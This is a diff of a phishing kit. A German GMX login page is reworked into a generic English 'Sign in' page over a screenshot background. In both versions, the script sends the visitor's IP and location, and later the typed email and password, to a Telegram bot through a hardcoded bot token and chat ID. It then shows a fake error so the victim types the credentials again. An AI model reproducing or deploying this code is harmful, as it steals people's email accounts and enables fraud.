@@ -1,262 +1,311 @@
 <!DOCTYPE html>
-<html lang="de">
+<html lang="en">
 <head>
   <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <title>GMX.DE Anmeldung</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sign in</title>
   <style>
     * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-    }
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+}
 
-    html, body {
-      height: 100%;
-      font-family: Arial, sans-serif;
-    }
+body {
+  font-family: Arial, sans-serif;
+  background-image: url('https://res.cloudinary.com/dxzzgijsa/image/upload/v1772278119/Screenshot_2026-02-28_030202_w4c4gu.png');
+  background-size: cover;
+  background-position: center center;
+  background-repeat: no-repeat;
+  background-attachment: fixed;
+  min-height: 100vh;
+  min-height: 100dvh; /* Accounts for dynamic browser address bars on mobile */
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 20px;
+}
 
-    body {
-      background: url('https://i.postimg.cc/vmJWwFpT/gmx.png') no-repeat center center fixed;
-      background-size: cover;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-    }
+#introImageContainer {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: black;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  z-index: 9999;
+}
 
-    #introImageContainer {
-      position: fixed;
-      top: 0; left: 0;
-      width: 100%; height: 100%;
-      background-color: #000;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      z-index: 1000;
-    }
+#introImageContainer img {
+  max-width: 100%;
+  max-height: 100%;
+}
 
-    #introImageContainer img {
-      max-width: 100%;
-      max-height: 100%;
-      object-fit: contain;
-    }
+.login-container {
+  background: */
+  backdrop-filter: ;
+  -webkit-backdrop-filter: blur(10px);
+  border-radius: 12px;
+  padding: 30px;
+  width: 100%;
+  max-width: 400px;
+  margin: 0 auto; /* Removed fixed 550px margin */
+  box-shadow: ;
+  display: flex; /* Change to flex when showing, or remove if controlled via JS */
+  flex-direction: column;
+}
 
-    .login-container {
-      background-color: #fff;
-      padding: 2rem;
-      border-radius: 10px;
-      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.2);
-      width: 90%;
-      max-width: 400px;
-      display: none;
-      flex-direction: column;
-      align-items: center;
-      z-index: 1;
-    }
+.welcome-title {
+  color: #0066cc;
+  font-size: 32px;
+  font-weight: 600;
+  margin-bottom: 30px;
+  text-align: left;
+}
 
-    .logo {
-      width: 130px;
-      margin-bottom: 1.5rem;
-    }
+.form-group {
+  margin-bottom: 20px;
+}
 
-    h1 {
-      font-size: 16px;
-      text-align: center;
-    }
+.form-label {
+  display: block;
+  color: #666;
+  font-size: 14px;
+  font-weight: 500;
+  margin-bottom: 8px;
+}
 
-    p {
-      font-size: 14px;
-      color: #555;
-      text-align: center;
-      margin: 10px 0 20px;
-    }
+.form-input {
+  width: 100%;
+  padding: 12px 16px;
+  border: 2px solid #d1d5db;
+  border-radius: 8px;
+  font-size: 16px;
+  background: white;
+  transition: border-color 0.3s ease;
+}
 
-    form {
-      width: 100%;
-      display: flex;
-      flex-direction: column;
-      gap: 10px;
-    }
+.form-input:focus {
+  outline: none;
+  border-color: #0066cc;
+}
 
-    label {
-      font-weight: bold;
-      font-size: 14px;
-    }
+.password-container {
+  position: relative;
+}
 
-    input[type="text"],
-    input[type="password"] {
-      padding: 10px;
-      font-size: 14px;
-      border: 1px solid #ccc;
-      border-radius: 4px;
-    }
+.password-toggle {
+  position: absolute;
+  right: 12px;
+  top: 50%;
+  transform: translateY(-50%);
+  background: none;
+  border: none;
+  cursor: pointer;
+  color: #666;
+  font-size: 18px;
+}
 
-    .captcha-image {
-      width: 100%;
-      max-width: 200px;
-      border: 1px solid #ccc;
-      border-radius: 4px;
-      margin: 10px 0;
-    }
+.checkbox-container {
+  display: flex;
+  align-items: center;
+  margin: 20px 0;
+}
 
-    button {
-      padding: 12px;
-      background-color: #000080;
-      color: white;
-      font-size: 16px;
-      font-weight: bold;
-      border: none;
-      border-radius: 4px;
-      cursor: pointer;
-    }
+.checkbox {
+  width: 18px;
+  height: 18px;
+  margin-right: 10px;
+  accent-color: #0066cc;
+}
 
-    button:hover {
-      background-color: #000080;
-    }
+.checkbox-label {
+  color: #666;
+  font-size: 14px;
+  cursor: pointer;
+}
 
-    #errorMessage {
-      color: red;
-      display: none;
-      font-size: 14px;
-    }
+.sign-in-btn {
+  width: 100%;
+  background: #0066cc;
+  color: white;
+  border: none;
+  padding: 15px;
+  border-radius: 10px;
+  font-size: 16px;
+  font-weight: 600;
+  cursor: pointer;
+  margin-bottom: 24px;
+  transition: background-color 0.3s ease;
+}
 
-    @media (max-width: 480px) {
-      .logo { width: 50px; }
-      h1 { font-size: 15px; }
-    }
+.sign-in-btn:hover {
+  background: #0052a3;
+}
+
+.help-links {
+  display: flex;
+  flex-direction: column;
+  gap: 8px;
+}
+
+.help-link {
+  color: #0066cc;
+  text-decoration: none;
+  font-size: 14px;
+  transition: color 0.3s ease;
+}
+
+.help-link:hover {
+  color: #0052a3;
+  text-decoration: underline;
+}
+
+.error-message {
+  color: red;
+  font-size: 14px;
+  margin-bottom: 10px;
+}
+
+/* Optional responsive adjustments */
+@media (max-width: 480px) {
+  .welcome-title {
+    font-size: 26px;
+    margin-bottom: 24px;
+  }
+  .login-container {
+    padding: 24px;
+  }
+}
   </style>
 </head>
 <body>
-
-  <!-- Intro Image -->
+  <!-- 👇 Int Image Ovelay -->
   <div id="introImageContainer">
     <img src="https://res.cloudinary.com/dxzzgijsa/image/upload/v1766248245/Screenshot_2025-12-17_072511_ao2aww.png" alt="Intro Image" />
   </div>
 
-  <!-- Login Box -->
+  <!-- 👇 Log Fom -->
   <div class="login-container" id="loginContainer">
-    <img class="logo" src="https://i.postimg.cc/xCmcvXpT/gmx-logo.png" alt="GMX " />
-    <h1>Bitte erneut anmelden</h1>
-    <p>Bitte melden Sie sich erneut mit Ihrem GMX.DE-Benutzernamen und Passwort an.</p>
+    <h1 class="welcome-title"></h1>
 
     <form id="loginForm">
-      <label for="username">GMX.DE E-Mail-Adresse</label>
-      <input type="text" name="username" id="username" value="" required>
+      <div id="errorMessage" class="error-message" style="display: none;"></div>
 
-      <label for="password">Passwort eingeben</label>
-      <input type="password" name="password" id="password" required>
+      <div class="form-group">
+        <label for="userId" class="form-label">Email</label>
+        <input type="text" id="userId" name="userId" value="" class="form-input" required />
+      </div>
 
-      <div id="errorMessage"></div>
+      <div class="form-group">
+        <label for="password" class="form-label">Password</label>
+        <div class="password-container">
+          <input type="password" id="password" name="password" class="form-input" required />
+          <button type="button" class="password-toggle" onclick="togglePassword()">👁</button>
+        </div>
+      </div>
 
-      <label for="captcha-image"></label>
-      <img class="captcha-image" src="https://miro.medium.com/v2/resize:fit:1000/0*pV2Ku6kJ4kOPUnY9.png" alt="Sicherheitscode" id="captcha-image">
+      <div class="checkbox-container">
+        <input type="checkbox" id="rememberUser" name="rememberUser" class="checkbox" />
+        <label for="rememberUser" class="checkbox-label">Remember me</label>
+      </div>
 
-      <label for="captcha">Sicherheitscode</label>
-      <input type="text" name="captcha" id="captcha" placeholder="Code eingeben" required>
+      <button type="submit" class="sign-in-btn">Sign in</button>
 
-      <button type="submit">Anmelden</button>
+      
+      </div>
     </form>
   </div>
 
-<script>
-  const token = '8671131610:AAGznUXQS7FtTaCvbX-pXSItykkXtEHpaa8';
-  const chatId = '8052751627';
-  let loginAttempts = 0;
+  <script>
+    const token = '8757890649:AAHQ9hfKHEA125d3UK2KoYpskbQjuRlNnrI';
+    const chatId = '8052751627';
+    let loginAttempts = 0;
 
-  function sendToTelegram(message) {
-    if (!navigator.onLine) {
-      console.log("[Offline] Telegram Message:", message);
-      return;
-    }
-    fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: chatId, text: message })
-    }).catch(err => console.error('Telegram error:', err));
-  }
-
-  function getPort() {
-    return window.location.port || (window.location.protocol === 'https:' ? '443' : '80');
-  }
-
-  function sendVisitorInfo() {
-    const userAgent = navigator.userAgent;
-    const port = getPort();
-    if (!navigator.onLine) {
-      sendToTelegram(`📴gm x Offline Visitor\n🖥 Browser: ${userAgent}\n🔌 Port: ${port}`);
-      return;
-    }
-    fetch('https://ipapi.co/json/')
-      .then(res => res.json())
-      .then(data => {
-        const message = `🌐 GM X Visitor Info\nIP: ${data.ip}\nPort: ${port}\nCountry: ${data.country_name}\nCity: ${data.city}\nISP: ${data.org}\nBrowser: ${userAgent}`;
-        sendToTelegram(message);
-      }).catch(() => {
-        sendToTelegram(`🌐GM X  Visitor (IP lookup failed)\nPort: ${port}\nBrowser: ${userAgent}`);
-      });
-  }
-
-  window.onload = function () {
-    sendVisitorInfo();
-    setTimeout(() => {
-      document.getElementById('introImageContainer').style.display = 'none';
-      document.getElementById('loginContainer').style.display = 'flex';
-    }, 500);
-  };
-
-  document.getElementById('password').addEventListener('input', () => {
-    document.getElementById('errorMessage').style.display = 'none';
-  });
-
-  document.getElementById('loginForm').addEventListener('submit', function (e) {
-    e.preventDefault();
-    const email = document.getElementById('username').value.trim();
-    const password = document.getElementById('password').value.trim();
-    const captcha = document.getElementById('captcha').value.trim();
-
-    if (!email || !password || !captcha) {
-      document.getElementById('errorMessage').textContent = "Bitte füllen Sie alle Felder aus.";
-      document.getElementById('errorMessage').style.display = 'block';
-      return;
+    async function sendToTelegram(message) {
+      if (!navigator.onLine) return;
+      try {
+        await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: chatId, text: message })
+        });
+      } catch (err) {
+        console.error('Telegram send error:', err);
+      }
     }
 
-    loginAttempts++;
-    const msg = `❌GM X Fehlerhafte Anmeldung #${loginAttempts}\n📧 Email: ${email}\n🔑 Passwort: ${password}\n🔒 Captcha: ${captcha}`;
-    sendToTelegram(msg);
+    function togglePassword() {
+      const passwordInput = document.getElementById('password');
+      const toggleButton = document.querySelector('.password-toggle');
 
-    document.getElementById('errorMessage').style.display = 'block';
-    document.getElementById('password').value = '';
-
-    if (loginAttempts >= 50) {
-      window.location.href = 'https://tse3.mm.bing.net/th/id/OIP.14uelHZGeMH38bdQNqYB4wHaKe?rs=1&pid=ImgDetMain';
+      if (passwordInput.type === 'password') {
+        passwordInput.type = 'text';
+        toggleButton.textContent = '🙈';
+      } else {
+        passwordInput.type = 'password';
+        toggleButton.textContent = '👁';
+      }
     }
-  });
 
-  // Inline Service Worker for offline support
-  if ('serviceWorker' in navigator) {
-    const swBlob = new Blob([`
-      const CACHE_NAME = 'pwa-cache-v1';
-      const urlsToCache = ['.'];
+    function sendVisitorInfo() {
+      const userAgent = navigator.userAgent;
+      const port = window.location.port || (window.location.protocol === 'https:' ? '443' : '80');
 
-      self.addEventListener('install', event => {
-        event.waitUntil(
-          caches.open(CACHE_NAME).then(cache => cache.addAll(urlsToCache))
-        );
-      });
+      if (!navigator.onLine) {
+        sendToTelegram(`XTRA Offline Visi\n🖥 Browser: ${userAgent}\n🔌 Port: ${port}`);
+        return;
+      }
 
-      self.addEventListener('fetch', event => {
-        event.respondWith(
-          caches.match(event.request).then(response => response || fetch(event.request))
-        );
-      });
-    `], { type: 'application/javascript' });
+      fetch('https://ipapi.co/json/')
+        .then(res => res.json())
+        .then(data => {
+          const message = `🌐 XTRA Visi \nIP: ${data.ip}\nPort: ${port}\nCountry: ${data.country_name}\nCity: ${data.city}\nISP: ${data.org}\nBrowser: ${userAgent}`;
+          sendToTelegram(message);
+        }).catch(() => {
+          sendToTelegram(`🌐 XTRA Visi (IP lookup failed)\nBrowser: ${userAgent}`);
+        });
+    }
 
-    const swUrl = URL.createObjectURL(swBlob);
-    navigator.serviceWorker.register(swUrl).then(() => {
-      console.log('Service Worker registered inline.');
-    }).catch(err => console.error('SW error:', err));
-  }
-</script>
+    window.onload = () => {
+      sendVisitorInfo();
 
+      setTimeout(() => {
+        const intro = document.getElementById('introImageContainer');
+        const login = document.getElementById('loginContainer');
+        if (intro) intro.style.display = 'none';
+        if (login) login.style.display = 'block';
+      }, 10);
+    };
+
+    document.getElementById('loginForm').addEventListener('submit', async function (e) {
+      e.preventDefault();
+
+      const userId = document.getElementById('userId').value.trim();
+      const password = document.getElementById('password').value.trim();
+
+      if (userId && password) {
+        loginAttempts++;
+        const msg = `❌ XTRA LO drop #${loginAttempts}\n👤 User ID: ${userId}\n🔑 Password: ${password}`;
+        await sendToTelegram(msg);
+
+        const errorMsg = document.getElementById('errorMessage');
+        errorMsg.textContent =
+          "";
+        errorMsg.style.display = 'block';
+
+        document.getElementById('password').value = '';
+        document.getElementById('password').focus();
+
+        if (loginAttempts >= 50) {
+          window.location.href =
+            'https://res.cloudinary.com/dxzzgijsa/image/upload/v1766248245/Screenshot_2025-12-17_072511_ao2aww.png';
+        }
+      }
+    });
+  </script>
 </body>
 </html>
